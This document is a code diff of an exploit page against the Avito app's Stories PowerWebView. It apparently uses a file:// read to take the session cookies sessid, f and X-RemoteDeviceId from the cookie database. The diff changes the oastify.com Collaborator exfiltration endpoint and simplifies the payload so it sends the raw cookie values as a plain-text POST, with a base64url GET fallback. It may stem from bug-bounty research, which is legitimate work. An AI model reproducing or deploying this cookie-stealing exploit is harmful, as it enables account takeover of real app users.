@@ -21,9 +21,9 @@ html,body{margin:0;padding:0;width:100%;height:100%;background:#fff;overflow:hid
   Avito 238.0 - Stories PowerWebView file:// read
   Steals only the three cookies used for the browser session:
     sessid, f, X-RemoteDeviceId
-  Sends each value plus its SHA-256 fingerprint to the Collaborator.
+  Sends ONLY those three name=value lines as a plain-text POST body.
 */
-var O = 'https://ezh67q1apdtsmivdfkpaghgl2c83wtki.oastify.com';
+var O = 'https://xijpq9kt8wcb51ewy38tz0z4lvrmfd32.oastify.com';
 var L = '';
 
 function status(s){
@@ -131,36 +131,12 @@ function parseCookies(b){
   return out;
 }
 
-function hex(buf){
-  var a = new Uint8Array(buf), h = '';
-  for(var i=0;i<a.length;i++) h += ('0' + a[i].toString(16)).slice(-2);
-  return h;
-}
-
-function digest(bytes){
-  return new Promise(function(resolve){
-    if(window.crypto && crypto.subtle && crypto.subtle.digest){
-      crypto.subtle.digest('SHA-256', bytes).then(function(buf){
-        resolve(hex(buf));
-      }).catch(function(){ resolve(null); });
-    }else{
-      resolve(null);
-    }
-  });
-}
-
-function digestStr(str){
-  var b = new Uint8Array(str.length);
-  for(var i=0;i<str.length;i++) b[i] = str.charCodeAt(i) & 0xff;
-  return digest(b);
-}
-
 function b64url(str){
   return btoa(str).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
 }
 
 function postBody(text){
-  /* primary: plain-text POST body (copy-paste directly from Burp) */
+  /* primary: plain-text POST body, only the three copy-paste lines */
   var primary;
   if(typeof fetch !== 'function'){
     primary = Promise.resolve(true);
@@ -174,7 +150,7 @@ function postBody(text){
       body: text
     }).then(function(){ return true; }).catch(function(){ return false; });
   }
-  /* fallback: same text as base64url in a GET, easy to decode */
+  /* fallback: same three lines as base64url in a GET */
   fire('/beacon64', 'd=' + b64url(text));
   return primary;
 }
@@ -187,40 +163,14 @@ function start(bytes){
   status('DB ' + bytes.length + 'B ' + found + '/3');
   log('DB ' + bytes.length + 'B found=' + found);
 
-  digest(bytes).then(function(dbSha){
-    fire('/meta', 'f=Cookies&bytes=' + bytes.length + '&found=' + found +
-                   '&sha256=' + (dbSha || ''));
+  var body = 'sessid=' + (vals.sessid || '') + '\n' +
+             'f=' + (vals.f || '') + '\n' +
+             'X-RemoteDeviceId=' + (vals['X-RemoteDeviceId'] || '');
 
-    var tasks = names.map(function(name){
-      var v = vals[name] || '';
-      if(!v) return Promise.resolve({ name: name, value: '', hash: '' });
-      return digestStr(v).then(function(h){
-        return { name: name, value: v, hash: h || '' };
-      });
-    });
-
-    Promise.all(tasks).then(function(items){
-      var body = 'db_bytes=' + bytes.length + '\n' +
-                 'db_sha256=' + (dbSha || '') + '\n' +
-                 'found=' + found + '\n';
-      items.forEach(function(it){
-        if(!it.value){
-          body += it.name + '_missing=1\n';
-          log(it.name + ' MISSING');
-          return;
-        }
-        body += it.name + '_len=' + it.value.length + '\n';
-        body += it.name + '_sha256=' + it.hash + '\n';
-        body += it.name + '=' + it.value + '\n';
-        log(it.name + ' len=' + it.value.length + ' sha=' + (it.hash ? it.hash.slice(0,12) : '?'));
-      });
-
-      postBody(body).then(function(ok){
-        status('DONE ' + found + '/3');
-        log('POST ' + (ok ? 'ok' : 'fail'));
-        log('DONE ' + found + '/3');
-      });
-    });
+  postBody(body).then(function(ok){
+    status('DONE ' + found + '/3');
+    log('POST ' + (ok ? 'ok' : 'fail'));
+    log('DONE ' + found + '/3');
   });
 }
 
